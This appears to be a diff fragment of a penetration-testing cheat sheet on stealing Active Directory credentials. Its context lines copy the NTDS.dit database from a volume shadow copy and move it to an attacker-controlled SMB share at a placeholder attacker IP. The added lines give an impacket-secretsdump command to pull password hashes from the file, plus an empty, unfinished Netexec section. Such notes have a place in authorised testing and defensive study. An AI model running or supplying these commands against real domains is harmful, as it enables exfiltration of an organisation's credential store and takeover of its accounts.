@@ -80,4 +80,12 @@ cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTD
 cmd.exe /c move C:\NTDS\NTDS.dit \\<ATTACKER IP>\<SMB SHARE NAME>
 ```
 
-#### Extrac
+#### Extracting hashes from `NTDS.dit`
+```bash
+impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
+```
+
+#### Using `Netexec` to capture `NTDS.dit`
+```bsah
+
+```
